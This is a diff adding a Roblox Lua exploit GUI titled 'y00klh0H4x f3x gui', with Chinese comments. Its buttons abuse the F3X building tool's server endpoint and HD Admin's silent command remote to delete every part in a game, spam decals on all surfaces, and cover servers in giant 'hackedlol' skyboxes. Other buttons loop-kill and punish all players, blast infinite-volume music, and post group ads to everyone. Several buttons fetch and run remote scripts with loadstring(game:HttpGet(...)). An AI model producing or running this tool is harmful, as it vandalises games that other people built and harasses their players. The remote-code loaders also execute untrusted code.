@@ -1,0 +1,471 @@
+local player = game.Players.LocalPlayer 
+local screenGui = Instance.new("ScreenGui") 
+screenGui.Name = "y00klh0H4x f3x" 
+screenGui.ResetOnSpawn = false 
+screenGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling 
+screenGui.Parent = player:WaitForChild("PlayerGui") 
+
+-- 扩大0.06倍：400 * 1.06 = 424, 538 * 1.06 = 570
+local mainFrame = Instance.new("Frame") 
+mainFrame.Size = UDim2.new(0, 424, 0, 570) 
+mainFrame.Position = UDim2.new(0.5, -212, 0.5, -285) 
+mainFrame.BackgroundColor3 = Color3.fromRGB(15, 0, 0) 
+mainFrame.BorderSizePixel = 0 
+mainFrame.Parent = screenGui 
+
+local fc = Instance.new("UICorner") 
+fc.CornerRadius = UDim.new(0, 10) 
+fc.Parent = mainFrame 
+
+local fg = Instance.new("UIGradient") 
+fg.Color = ColorSequence.new{ ColorSequenceKeypoint.new(0, Color3.fromRGB(40, 0, 0)), ColorSequenceKeypoint.new(1, Color3.fromRGB(120, 0, 0)) } 
+fg.Parent = mainFrame 
+
+-- 修复：改为mainFrame 
+Instance.new("UIDragDetector", mainFrame) 
+
+local title = Instance.new("TextLabel") 
+title.Size = UDim2.new(1, 0, 0, 60)  -- 稍微增大
+title.BackgroundTransparency = 1 
+title.Text = "y00klh0H4x f3x gui" 
+title.TextColor3 = Color3.fromRGB(255, 0, 0) 
+title.TextScaled = true 
+title.Font = Enum.Font.GothamBlack 
+title.Parent = mainFrame 
+
+-- 定义网格布局参数
+local buttonWidth = 120  -- 扩大0.06倍：100 * 1.06 ≈ 106，取120更整齐
+local buttonHeight = 53   -- 50 * 1.06 ≈ 53
+local buttonPadding = 8   -- 按钮间距
+local columns = 3         -- 3列布局
+local startX = 20         -- 起始X位置
+local startY = 70         -- 起始Y位置（标题下面）
+
+-- 创建按钮的函数
+local function makeBtn(name, text, position)
+    local btn = Instance.new("TextButton") 
+    btn.Name = name 
+    btn.Text = text 
+    btn.Size = UDim2.new(0, buttonWidth, 0, buttonHeight)
+    btn.Position = position
+    btn.BackgroundColor3 = Color3.new(1,1,1) 
+    btn.BorderSizePixel = 0 
+    btn.TextColor3 = Color3.new(0,0,0) 
+    btn.TextScaled = true 
+    btn.Font = Enum.Font.GothamBold 
+    btn.Parent = mainFrame 
+
+    local c = Instance.new("UICorner") 
+    c.CornerRadius = UDim.new(0, 10) 
+    c.Parent = btn 
+
+    local g = Instance.new("UIGradient") 
+    g.Color = ColorSequence.new{ ColorSequenceKeypoint.new(0, Color3.fromRGB(80, 0, 0)), ColorSequenceKeypoint.new(1, Color3.fromRGB(200, 0, 0)) } 
+    g.Parent = btn 
+    return btn 
+end 
+
+-- 定义按钮列表（按从左到右，从上到下的顺序）
+local buttons = {
+    -- 第一行
+    {name = "Hint", text = "title all y00klh0H4x", col = 0, row = 0},
+    {name = "Sky1", text = "skybox", col = 1, row = 0},
+    {name = "Sky2", text = "skybox 2 y00klh0H4x", col = 2, row = 0},
+    
+    -- 第二行
+    {name = "Sky3", text = "skybox 3", col = 0, row = 1},
+    {name = "Sky4", text = "skybox 4", col = 1, row = 1},
+    {name = "Sky5", text = "skybox 5", col = 2, row = 1},
+    
+    -- 第三行
+    {name = "Btools", text = "Btools", col = 0, row = 2},
+    {name = "Decal", text = "decal", col = 1, row = 2},
+    {name = "R6", text = "R6", col = 2, row = 2},
+    
+    -- 第四行
+    {name = "Disco", text = "unmusic", col = 0, row = 3},
+    {name = "Undisco", text = "music 2", col = 1, row = 3},
+    {name = "Avatar", text = "avatar all", col = 2, row = 3},
+    
+    -- 第五行
+    {name = "Theme", text = "theme", col = 0, row = 4},
+    {name = "Msg", text = "message", col = 1, row = 4},
+    {name = "Msg2", text = "loopkill all", col = 2, row = 4},
+    
+    -- 第六行
+    {name = "Slap", text = "k00pkidd gui f3x", col = 0, row = 5},
+    {name = "Meep", text = "t00kshaf1y gui 2", col = 1, row = 5},
+    {name = "Z00", text = "LNicky gui f3x", col = 2, row = 5},
+    
+    -- 第七行（新增按钮单独一行）
+    {name = "Rebuild", text = "重建环境", col = 1, row = 6},
+}
+
+-- 创建按钮并计算位置
+local buttonInstances = {}
+for i, btnInfo in ipairs(buttons) do
+    local x = startX + (btnInfo.col * (buttonWidth + buttonPadding))
+    local y = startY + (btnInfo.row * (buttonHeight + buttonPadding))
+    
+    buttonInstances[btnInfo.name] = makeBtn(
+        btnInfo.name, 
+        btnInfo.text, 
+        UDim2.new(0, x, 0, y)
+    )
+end
+
+-- 为了方便引用，给每个按钮变量赋值
+local btnHint = buttonInstances.Hint
+local btnSky1 = buttonInstances.Sky1
+local btnSky2 = buttonInstances.Sky2
+local btnSky3 = buttonInstances.Sky3
+local btnSky4 = buttonInstances.Sky4
+local btnSky5 = buttonInstances.Sky5
+local btnBtools = buttonInstances.Btools
+local btnDecal = buttonInstances.Decal
+local btnR6 = buttonInstances.R6
+local btnDisco = buttonInstances.Disco
+local btnUndisco = buttonInstances.Undisco
+local btnAvatar = buttonInstances.Avatar
+local btnTheme = buttonInstances.Theme
+local btnMsg = buttonInstances.Msg
+local btnMsg2 = buttonInstances.Msg2
+local btnSlap = buttonInstances.Slap
+local btnMeep = buttonInstances.Meep
+local btnZ00 = buttonInstances.Z00
+local btnRebuild = buttonInstances.Rebuild
+
+local function getSyncTool() 
+    local tool 
+    for _, v in pairs(player:GetDescendants()) do 
+        if v.Name == "SyncAPI" then 
+            tool = v.Parent 
+            break 
+        end 
+    end 
+    if not tool then 
+        for _, v in pairs(game.ReplicatedStorage:GetDescendants()) do 
+            if v.Name == "SyncAPI" then 
+                tool = v.Parent 
+                break 
+            end 
+        end 
+    end 
+    return tool 
+end 
+
+local function runSync(args) 
+    local tool = getSyncTool() 
+    if tool and tool.SyncAPI and tool.SyncAPI.ServerEndpoint then 
+        tool.SyncAPI.ServerEndpoint:InvokeServer(unpack(args)) 
+    end 
+end 
+
+local function Sky(id) 
+    local char = player.Character or player.CharacterAdded:Wait() 
+    local root = char:FindFirstChild("HumanoidRootPart") 
+    if not root then return end 
+    
+    local cf = root.CFrame 
+    local pos = CFrame.new(math.floor(cf.X), math.floor(cf.Y), math.floor(cf.Z)) + Vector3.new(0,6,0) 
+    
+    runSync({"CreatePart", "Normal", pos, workspace}) 
+    task.wait(0.1) 
+    
+    for _, v in pairs(workspace:GetDescendants()) do 
+        if v:IsA("BasePart") and math.abs(v.Position.X - pos.X) < 10 and math.abs(v.Position.Z - pos.Z) < 10 then 
+            runSync({"SetName", {v}, "Skybox"}) 
+            runSync({"CreateMeshes", {{["Part"] = v}}}) 
+            runSync({"SyncMesh", {{["Part"] = v, ["MeshId"] = "rbxassetid://111891702759441"}}}) 
+            runSync({"SyncMesh", {{["Part"] = v, ["TextureId"] = "rbxassetid://"..id}}}) 
+            runSync({"SyncMesh", {{["Part"] = v, ["Scale"] = Vector3.new(7200,7200,7200)}}}) 
+            runSync({"SetLocked", {v}, true}) 
+        end 
+    end 
+    
+    if game.Lighting:FindFirstChild("Sky") then 
+        game.Lighting.Sky:Destroy() 
+    end 
+end 
+
+local function DecalSpam(id) 
+    for _, v in pairs(workspace:GetDescendants()) do 
+        if v:IsA("BasePart") then 
+            task.spawn(function() 
+                runSync({"SetLocked", {v}, false}) 
+                for _, face in pairs(Enum.NormalId:GetEnumItems()) do 
+                    runSync({"CreateTextures", {{["Part"] = v, ["Face"] = face, ["TextureType"] = "Decal"}}}) 
+                    runSync({"SyncTexture", {{["Part"] = v, ["Face"] = face, ["TextureType"] = "Decal", ["Texture"] = "rbxassetid://"..id}}}) 
+                end 
+            end) 
+        end 
+    end 
+end 
+
+local function hdCommand(cmdStr) 
+    local rs = game:GetService("ReplicatedStorage") 
+    if rs:FindFirstChild("HDAdminHDClient") and rs.HDAdminHDClient.Signals:FindFirstChild("RequestCommandSilent") then 
+        rs.HDAdminHDClient.Signals.RequestCommandSilent:InvokeServer(cmdStr) 
+    end 
+end 
+
+-- 重建环境的函数 
+local function rebuildEnvironment() 
+    local ReplicatedStorage = game:GetService("ReplicatedStorage") 
+    local RequestCommand = ReplicatedStorage:WaitForChild("HDAdminHDClient").Signals.RequestCommandSilent 
+    
+    RequestCommand:InvokeServer(";btools me") 
+    RequestCommand:InvokeServer(";fogcolor black") 
+    wait(0.4) 
+    RequestCommand:InvokeServer(";punish all") 
+    wait(0.1) 
+    
+    local player = game.Players.LocalPlayer 
+    local char = player.Character 
+    local backpack = player.Backpack 
+    
+    local function getf3x() 
+        for _, v in ipairs(backpack:GetChildren()) do 
+            if v:FindFirstChild("SyncAPI") then 
+                return v 
+            end 
+        end 
+        for _, v in ipairs(char:GetChildren()) do 
+            if v:FindFirstChild("SyncAPI") then 
+                return v 
+            end 
+        end 
+        return nil 
+    end 
+    
+    local f3x = getf3x() 
+    if not f3x then 
+        warn("你没有F3X工具") 
+        return 
+    end 
+    
+    local syncapi = f3x.SyncAPI 
+    local serverendpoint = syncapi.ServerEndpoint 
+    
+    local function delete(part) 
+        local args = { [1] = "Remove", [2] = { [1] = part } } 
+        serverendpoint:InvokeServer(unpack(args)) 
+    end 
+    
+    local function deleteall() 
+        for _, v in ipairs(workspace:GetDescendants()) do 
+            if v:IsA("BasePart") or v:IsA("UnionOperation") then 
+                spawn(function() 
+                    delete(v) 
+                end) 
+            end 
+        end 
+    end 
+    
+    deleteall() 
+    RequestCommand:InvokeServer(";fogcolor black ;time") 
+    
+    local function resize(part,size,cf) 
+        local args = { [1] = "SyncResize", [2] = { [1] = { ["Part"] = part, ["CFrame"] = cf, ["Size"] = size } } } 
+        serverendpoint:InvokeServer(unpack(args)) 
+    end 
+    
+    local function syncmaterial(part,mate,trans) 
+        local args = { [1] = "SyncMaterial", [2] = { [1] = { ["Part"] = part, ["Material"] = mate } } } 
+        serverendpoint:InvokeServer(unpack(args)) 
+    end 
+    
+    local function transparency(part,trans) 
+        local args = { [1] = "SyncMaterial", [2] = { [1] = { ["Part"] = part, ["Transparency"] = trans } } } 
+        serverendpoint:InvokeServer(unpack(args)) 
+    end 
+    
+    local function color(part, color) 
+        local args = { [1] = "SyncColor", [2] = { [1] = { ["Part"] = part, ["Color"] = color, ["UnionColoring"] = false } } } 
+        serverendpoint:InvokeServer(unpack(args)) 
+    end 
+    
+    local function syncmeshid(part, id) 
+        local args = { [1] = "SyncMesh", [2] = { [1] = { ["Part"] = part, ["MeshId"] = "rbxassetid://"..id } } } 
+        serverendpoint:InvokeServer(unpack(args)) 
+    end 
+    
+    local function makemesh(part) 
+        local args = { [1] = "CreateMeshes", [2] = { [1] = { ["Part"] = part } } } 
+        serverendpoint:InvokeServer(unpack(args)) 
+    end 
+    
+    local function syncmeshsize(part, vectora) 
+        local args = { [1] = "SyncMesh", [2] = { [1] = { ["Part"] = part, ["Scale"] = vectora } } } 
+        serverendpoint:InvokeServer(unpack(args)) 
+    end 
+    
+    local function syncmeshtexture(part, id) 
+        local args = { [1] = "SyncMesh", [2] = { [1] = { ["Part"] = part, ["TextureId"] = "rbxassetid://"..id } } } 
+        serverendpoint:InvokeServer(unpack(args)) 
+    end 
+    
+    local function name(part, stringa) 
+        local args = { [1] = "SetName", [2] = { [1] = part }, [3] = stringa } 
+        serverendpoint:InvokeServer(unpack(args)) 
+    end 
+    
+    local function lock(part, boolean) 
+        local args = { [1] = "SetLocked", [2] = { [1] = part }, [3] = boolean } 
+        serverendpoint:InvokeServer(unpack(args)) 
+    end 
+    
+    local function setcollision(part, booleana) 
+        local args = { [1] = "SyncCollision", [2] = { [1] = { ["Part"] = part, ["CanCollide"] = booleana } } } 
+        serverendpoint:InvokeServer(unpack(args)) 
+    end 
+    
+    local function setanchor(part, boolean) 
+        local args = { [1] = "SyncAnchor", [2] = { [1] = { ["Part"] = part, ["Anchored"] = boolean } } } 
+        serverendpoint:InvokeServer(unpack(args)) 
+    end 
+    
+    local function createdecal(part, side) 
+        local args = { [1] = "CreateTextures", [2] = { [1] = { ["Part"] = part, ["Face"] = side, ["TextureType"] = "Decal" } } } 
+        serverendpoint:InvokeServer(unpack(args)) 
+    end 
+    
+    local function setdecal(part, asset, side) 
+        local args = { [1] = "SyncTexture", [2] = { [1] = { ["Part"] = part, ["Face"] = side, ["TextureType"] = "Decal", ["Texture"] = "rbxassetid://".. asset } } } 
+        serverendpoint:InvokeServer(unpack(args)) 
+    end 
+    
+    local function makerealmbase() 
+        local position = CFrame.new(0, 5, 0) 
+        local base = serverendpoint:InvokeServer("CreatePart", "Normal", position, workspace) 
+        resize(base, Vector3.new(512, 16, 512), position) 
+        syncmaterial(base, Enum.Material.Concrete) 
+        color(base, Color3.new(0.513725, 0.513725, 0.513725)) 
+        name(base, "loltroll") 
+        lock(base, true) 
+        
+        local spawnpos = CFrame.new(34.5, 8.1, -26) 
+        local spawna = serverendpoint:InvokeServer("CreatePart", "Spawn", spawnpos, workspace) 
+        resize(spawna, Vector3.new(20, 10, 20), spawnpos) 
+        name(spawna, "SpawnLocation") 
+        lock(spawna, true) 
+        createdecal(spawna, Enum.NormalId.Top) 
+        setdecal(spawna, "115667025445566", Enum.NormalId.Top) 
+        transparency(spawna, 1) 
+        
+        local pos = CFrame.new(74.143, 24, -25.232) 
+        local rules = serverendpoint:InvokeServer("CreatePart", "Normal", pos, workspace) 
+        transparency(rules, 0) 
+        setcollision(rules, false) 
+        createdecal(rules, Enum.NormalId.Left) 
+        setdecal(rules, "94477536311917", Enum.NormalId.Left) 
+        color(rules, Color3.new(1, 1, 1)) 
+        resize(rules, Vector3.new(4, 23, 37), pos) 
+        
+        local pos = CFrame.new(1.143, 24, -25.232) 
+        local bad = serverendpoint:InvokeServer("CreatePart", "Normal", pos, workspace) 
+        transparency(bad, 1) 
+        setcollision(bad, false) 
+        createdecal(bad, Enum.NormalId.Right) 
+        setdecal(bad, "71374213142418", Enum.NormalId.Right) 
+        resize(bad, Vector3.new(4, 23, 37), pos) 
+    end 
+    
+    local function sky() 
+        local position = CFrame.new(0, 5, 0) 
+        local sky = serverendpoint:InvokeServer("CreatePart", "Normal", position, workspace) 
+        makemesh(sky) 
+        syncmeshid(sky, "115667025445566") 
+        syncmeshtexture(sky, "71374213142418") 
+        syncmeshsize(sky, Vector3.new(99999, 99999, 99999)) 
+        lock(sky, true) 
+        name(sky, "hackedlol") 
+        setcollision(sky, false) 
+    end 
+    
+    local function realm() 
+        sky() 
+        makerealmbase() 
+    end 
+    
+    realm() 
+    RequestCommand:InvokeServer(";res all") 
+end 
+
+btnHint.MouseButton1Click:Connect(function() 
+    hdCommand(";title all team y00klh0H4x join today!") 
+end) 
+
+btnSky1.MouseButton1Click:Connect(function() 
+    Sky("71374213142418") 
+end) 
+
+btnSky2.MouseButton1Click:Connect(function() 
+    Sky("94477536311917") 
+end) 
+
+btnSky3.MouseButton1Click:Connect(function() 
+    Sky("115667025445566") 
+end) 
+
+btnSky4.MouseButton1Click:Connect(function() 
+    Sky("75219444165420") 
+end) 
+
+btnSky5.MouseButton1Click:Connect(function() 
+    Sky("71374213142418") 
+end) 
+
+btnSlap.MouseButton1Click:Connect(function() 
+    loadstring(game:HttpGet("https://rawscripts.net/raw/Universal-Script-k00pgui-v8-F3X-EDITON-52670"))() 
+end) 
+
+btnMeep.MouseButton1Click:Connect(function() 
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/XiaduhuhBL/idk/1953f4458612bc184b930ba3c84817326bf19b1a/djjs"))() 
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/XiaduhuhBL/hsha/00b230415437cbcf390efbd632d1745a4fd13f14/haj"))() 
+end) 
+
+btnZ00.MouseButton1Click:Connect(function() 
+    loadstring(game:HttpGet("https://rawscripts.net/raw/Universal-Script-LNicky-Ultimate-F3X-Gui-42094"))() 
+end) 
+
+btnDisco.MouseButton1Click:Connect(function() 
+    hdCommand(";unmusic") 
+end) 
+
+btnUndisco.MouseButton1Click:Connect(function() 
+    hdCommand(";music 1847661821 ;volume inf ;pitch 0.123") 
+end) 
+
+btnBtools.MouseButton1Click:Connect(function() 
+    hdCommand(";btools") 
+end) 
+
+btnDecal.MouseButton1Click:Connect(function() 
+    DecalSpam("71374213142418") 
+end) 
+
+btnAvatar.MouseButton1Click:Connect(function() 
+    hdCommand(";r6 all"); hdCommand(";Char all abcdefghjkr9") 
+end) 
+
+btnR6.MouseButton1Click:Connect(function() 
+    hdCommand(";r6") 
+end) 
+
+btnMsg.MouseButton1Click:Connect(function() 
+    hdCommand(";serverMessage team y00klh0H4x join today!") 
+end) 
+
+btnMsg2.MouseButton1Click:Connect(function() 
+    hdCommand(";loopkill all") 
+end) 
+
+btnTheme.MouseButton1Click:Connect(function() 
+    hdCommand(";music 1839246711"); hdCommand(";volume Inf ;pitch 0.6") 
+end) 
+
+btnRebuild.MouseButton1Click:Connect(function() 
+    rebuildEnvironment() 
+    print("开始重建环境...") 
+end)
